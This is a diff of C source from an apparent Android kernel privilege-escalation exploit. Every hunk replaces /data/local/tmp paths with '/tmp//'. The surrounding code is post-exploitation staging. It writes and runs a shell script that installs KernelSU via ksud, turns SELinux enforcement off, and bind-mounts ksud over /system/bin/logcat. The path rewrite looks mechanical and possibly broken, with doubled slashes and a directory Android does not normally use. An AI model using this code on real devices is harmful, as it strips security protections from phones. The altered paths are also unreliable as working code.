@@ -1120,7 +1120,7 @@ static long slab_active(void)
 }
 
 /*
- * Every line is also appended to /data/local/tmp/timer_last.log and fsynced,
+ * Every line is also appended to /tmp//timer_last.log and fsynced,
  * so a kernel panic cannot destroy the evidence of which mode/payload ran.
  *
  * The file belongs to one exploit run: a top-level invocation truncates it
@@ -1138,7 +1138,7 @@ static void log_open(int argc, char **argv)
 
     if (!nested)
         flags |= O_TRUNC;
-    g_logfd = open("/data/local/tmp/timer_last.log", flags, 0644);
+    g_logfd = open("/tmp//timer_last.log", flags, 0644);
 }
 
 static void logf(const char *fmt, ...)
@@ -2959,8 +2959,8 @@ static void write_ksu_script_samsung(void)
         "echo \"[ksu] ctx=$(cat /proc/self/attr/current 2>/dev/null)\"\n"
         "PKG='";
     static const char script_tail[] =
-        "KSUD=/data/local/tmp/w/ksud\n"
-        "[ -x \"$KSUD\" ] || KSUD=/data/local/tmp/ksud\n"
+        "KSUD=/tmp//w/ksud\n"
+        "[ -x \"$KSUD\" ] || KSUD=/tmp//ksud\n"
         "if [ ! -x \"$KSUD\" ]; then\n"
         "  echo '[ksu] ksud missing'; echo KSU_MISSING; exit 1\n"
         "fi\n"
@@ -2972,12 +2972,12 @@ static void write_ksu_script_samsung(void)
         "if [ \"${KSIZE:-0}\" -lt 1000000 ]; then\n"
         "  echo '[ksu] ksud too small'; echo KSU_MISSING; exit 1\n"
         "fi\n"
-        /* The patched upstream build renames /data/local/tmp/.ksud-stage onto
+        /* The patched upstream build renames /tmp//.ksud-stage onto
          * /data/adb/ksud before loading the module, because it cannot write
          * there once the module changes its context.  Copy on every run (the
          * rename consumes it); the diabl0w build ignores the file. */
-        "cp -f \"$KSUD\" /data/local/tmp/.ksud-stage 2>/dev/null && "
-        "chmod 755 /data/local/tmp/.ksud-stage\n"
+        "cp -f \"$KSUD\" /tmp//.ksud-stage 2>/dev/null && "
+        "chmod 755 /tmp//.ksud-stage\n"
         /* late-load registers the module asynchronously; probe with a
          * settle delay like the reference does. */
         "live() { sleep 1; grep -qi kernelsu /proc/modules 2>/dev/null "
@@ -3037,10 +3037,10 @@ static void write_ksu_script_samsung(void)
         "fi\n"
         /* Evidence that must survive a panic: the module's klog (KDP/RKP
          * detection, hook installation) is only in dmesg. */
-        "dmesg | tail -n 4000 > /data/local/tmp/w/dmesg_after_load.log "
+        "dmesg | tail -n 4000 > /tmp//w/dmesg_after_load.log "
         "2>&1\n"
         "echo \"[ksu] enf=$(getenforce)\"\n";
-    int fd = open("/data/local/tmp/ksu_stage.sh",
+    int fd = open("/tmp//ksu_stage.sh",
                   O_WRONLY | O_CREAT | O_TRUNC, 0755);
 
     if (fd < 0)
@@ -3054,7 +3054,7 @@ static void write_ksu_script_samsung(void)
     write_runtime_env(fd);
     (void)!write(fd, script_tail, sizeof(script_tail) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/ksu_stage.sh", 0755);
+    (void)chmod("/tmp//ksu_stage.sh", 0755);
 }
 
 /*
@@ -3134,13 +3134,13 @@ static int resolve_ksu_manager(char *pkg, size_t pkg_len,
  * reuse the stage: a DirtyWrap or CVE-2026-143466 profile names its own
  * module family and must not inherit the timer's.
  *
- * Returns 1 when /data/local/tmp/ksu_stage.sh is in place.
+ * Returns 1 when /tmp//ksu_stage.sh is in place.
  */
 int timer_ksu_stage_write(const char *ksu_kmi)
 {
     static const char script_head[] =
         "#!/system/bin/sh\n"
-        "chmod 755 /data/local/tmp/ksu_stage.sh 2>/dev/null\n"
+        "chmod 755 /tmp//ksu_stage.sh 2>/dev/null\n"
         "echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n"
         "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
         /* Try upstream KernelSU, KernelSU-Next, SukiSU Ultra and
@@ -3227,16 +3227,16 @@ int timer_ksu_stage_write(const char *ksu_kmi)
         "if [ -z \"$KSUD\" ] && [ -n \"$APK\" ] && "
         "command -v unzip >/dev/null 2>&1; then\n"
         "  for e in lib/arm64-v8a/libksud.so lib/arm64/libksud.so; do\n"
-        "    unzip -p \"$APK\" \"$e\" > /data/local/tmp/libksud.so 2>/dev/null\n"
-        "    if [ -s /data/local/tmp/libksud.so ]; then\n"
-        "      chmod 755 /data/local/tmp/libksud.so\n"
-        "      KSUD=/data/local/tmp/libksud.so\n"
+        "    unzip -p \"$APK\" \"$e\" > /tmp//libksud.so 2>/dev/null\n"
+        "    if [ -s /tmp//libksud.so ]; then\n"
+        "      chmod 755 /tmp//libksud.so\n"
+        "      KSUD=/tmp//libksud.so\n"
         "      break\n"
         "    fi\n"
         "  done\n"
         "fi\n"
         "if [ ! -x \"$KSUD\" ]; then\n"
-        "  for c in /data/local/tmp/ksud /data/adb/ksu/bin/ksud; do\n"
+        "  for c in /tmp//ksud /data/adb/ksu/bin/ksud; do\n"
         "    if [ -x \"$c\" ]; then KSUD=\"$c\"; break; fi\n"
         "  done\n"
         "fi\n"
@@ -3249,7 +3249,7 @@ int timer_ksu_stage_write(const char *ksu_kmi)
         "[ -n \"$PKG\" ] || PKG=me.weishu.kernelsu\n"
         "if [ ! -x \"$KSUD\" ]; then\n"
         "  echo \"[ksu] ksud missing (tried: $PKGS, any user-0 package "
-        "with libksud.so, /data/local/tmp/ksud, /data/adb/ksu/bin/ksud)\"\n"
+        "with libksud.so, /tmp//ksud, /data/adb/ksu/bin/ksud)\"\n"
         "  echo KSU_MISSING\n"
         "  exit 1\n"
         "fi\n"
@@ -3257,7 +3257,7 @@ int timer_ksu_stage_write(const char *ksu_kmi)
          * has not installed /system/bin/su yet, and su is what makes
          * /data/adb readable, so probing for ksud afterwards finds nothing.
          * This path was executable from this stage, so it is used as-is. */
-        "echo \"$KSUD\" > /data/local/tmp/ksud_path 2>/dev/null\n"
+        "echo \"$KSUD\" > /tmp//ksud_path 2>/dev/null\n"
         "KSUVER=$(\"$KSUD\" --version 2>&1 | head -n1)\n"
         "echo \"[ksu] manager=$PKG ksud=$KSUD version=$KSUVER\"\n"
         /* ksud resolves unexported imports through /proc/kallsyms, and
@@ -3354,7 +3354,7 @@ int timer_ksu_stage_write(const char *ksu_kmi)
         "fi\n"
         "echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
         "echo \"[ksu] enforce=$(getenforce)\"\n";
-    int fd = open("/data/local/tmp/ksu_stage.sh",
+    int fd = open("/tmp//ksu_stage.sh",
                   O_WRONLY | O_CREAT | O_TRUNC, 0755);
 
     if (fd < 0)
@@ -3379,7 +3379,7 @@ int timer_ksu_stage_write(const char *ksu_kmi)
     write_runtime_env(fd);
     (void)!write(fd, script_tail, sizeof(script_tail) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/ksu_stage.sh", 0755);
+    (void)chmod("/tmp//ksu_stage.sh", 0755);
     return 1;
 }
 
@@ -6383,7 +6383,7 @@ static void samsung_worker_setup(void)
     if (unshare(CLONE_NEWNS) == 0)
     {
         (void)mount(NULL, "/", NULL, MS_REC | MS_PRIVATE, NULL);
-        if (mount("/data/local/tmp/w/ksud", "/system/bin/logcat", NULL,
+        if (mount("/tmp//w/ksud", "/system/bin/logcat", NULL,
                   MS_BIND, NULL) != 0)
             logf("[samsung] bind mount failed errno=%d\n", errno);
         else
@@ -6715,7 +6715,7 @@ static int wait_child_main(const char *mode, int samsung)
     {
         char *const envp[] = {
             (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
+            (char *)"HOME=/", (char *)"TMPDIR=/tmp/",
             (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
             NULL};
         pid_t w;
@@ -6755,7 +6755,7 @@ static int wait_child_main(const char *mode, int samsung)
         if (w == 0)
         {
             char *const av[] = {(char *)"sh",
-                                (char *)"/data/local/tmp/ksu_stage.sh", NULL};
+                                (char *)"/tmp//ksu_stage.sh", NULL};
             long sg = 0, su = 0;
             uid_t ru = 0, eu = 0, suid = 0;
             int se = 0;
@@ -6886,7 +6886,7 @@ static int wait_child_main(const char *mode, int samsung)
     {
         char *const envp[] = {
             (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
+            (char *)"HOME=/", (char *)"TMPDIR=/tmp/",
             (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
             NULL};
 
